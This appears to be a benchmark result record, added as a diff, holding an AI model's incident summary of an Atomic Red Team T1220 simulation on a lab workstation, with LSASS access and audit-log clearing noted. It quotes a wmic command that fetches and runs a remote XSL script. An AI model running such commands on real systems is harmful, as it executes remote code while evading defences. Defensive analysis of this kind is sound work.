@@ -1,0 +1,19 @@
+{
+ "id": "SDWIN-201017061100",
+ "prompt": "P0",
+ "model": "gemini-3.5-flash-lite",
+ "run": 1,
+ "summary": "**Incident Summary:**\n\nAn incident occurred on **WORKSTATION5** involving the user `wardog`, exhibiting behavior consistent with the Atomic Red Team test for **T1220 (XSL Script Processing via WMIC)**. \n\n**Key Activity Timeline:**\n1. **Initial Execution:** User `wardog` launched `calc.exe` (E0008) via Calculator app embedding (E0001, E0007).\n2. **Reconnaissance & Script Processing:** The user executed `wmic.exe` via `cmd.exe` to process an external XSL stylesheet hosted on GitHub:\n   `wmic process list /FORMAT:\"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1220/src/wmicscript.xsl\"` (E0020, E0026).\n3. **Network Activity:** `wmic.exe` initiated an outbound HTTPS connection (Port 443) to `raw.githubusercontent.com` (IP: `151.101.248.133`) to retrieve the remote stylesheet (E0081, E00126).\n4. **Process Interaction & Defense Evasion:** The activity triggered WMI provider execution (`WmiPrvSE.exe`) and interaction with system processes, LSASS access (E0051/E0052), and registry/certificate store queries (E0155-E0164). \n5. **Audit Clearing:** Event ID 1102 indicates that the Audit Log was cleared during or shortly after the execution (E0021), pointing to a deliberate attempt to cover tracks.\n\n**SOC Recommendation:**\nIsolate `WORKSTATION5` immediately. Investigate the scope of credential access (LSASS interaction), review network traffic for unauthorized external connections, and verify if the audit log clearing was part of authorized testing or an active compromise.",
+ "input_tokens": 34329,
+ "output_tokens": 434,
+ "seconds": 9.0,
+ "provider": "gemini",
+ "seed": 1,
+ "max_output_tokens": 16384,
+ "num_ctx": null,
+ "context_full": false,
+ "done_reason": "STOP",
+ "reasoning_tokens": null,
+ "resolved_model": "gemini-3.5-flash-lite",
+ "params_dropped": []
+}
